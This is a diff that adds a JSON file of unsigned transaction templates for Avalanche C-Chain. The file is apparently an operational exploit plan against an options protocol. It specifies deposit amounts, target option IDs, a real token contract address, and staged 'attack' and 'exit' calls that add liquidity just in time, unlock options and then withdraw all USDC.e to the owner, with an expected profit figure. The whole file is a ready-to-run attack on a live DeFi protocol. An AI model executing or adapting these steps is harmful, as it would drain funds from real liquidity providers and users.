@@ -1,0 +1,23 @@
+{
+  "unsigned": true,
+  "chain": "Avalanche C-Chain",
+  "chain_id": 43114,
+  "note": "Unsigned templates. OddzJitExecutor is deployed fresh in STAGE=attack; its address and exact calldata are produced by forge script. All keys come from env only.",
+  "defaults": {
+    "USDC_DEPOSIT_POOL1": 291520624,
+    "USDC_DEPOSIT_POOL3": 204779376,
+    "TOTAL_DEPOSIT": 496300000,
+    "OPTION_IDS": [1125, 1126, 1127],
+    "REFS": ["18446744073709551616+806883", "18446744073709551616+805742", "36893488147419103232+202572"],
+    "PREMIUM_LOCKUP_SECONDS": 1209600,
+    "EXPECTED_GROSS_PROFIT_RAW": 16868385
+  },
+  "stage_attack": [
+    {"step": "deploy", "to": null, "data": "OddzJitExecutor(owner) creation bytecode", "value": "0x0"},
+    {"step": "approve", "to": "0xA7D7079b0FEaD91F3e65f86E8915Cb59c1a4C664", "selector": "approve(address,uint256)", "args": ["<EXECUTOR>", "496300000"], "value": "0x0"},
+    {"step": "attack", "to": "<EXECUTOR>", "selector": "attack(uint256,uint256)", "args": ["291520624", "204779376"], "value": "0x0", "note": "atomic: transferFrom owner, approve LP, addLiquidity Pool1+Pool3, unlock 1125/1126/1127"}
+  ],
+  "stage_exit": [
+    {"step": "exit", "to": "<EXECUTOR>", "selector": "exit()", "args": [], "value": "0x0", "note": "requires block.timestamp >= entryDay + 1209600; calls getDaysActiveLiquidity(dayNow) on Pool1/Pool3, removes both positions, transfers all USDC.e to owner"}
+  ]
+}
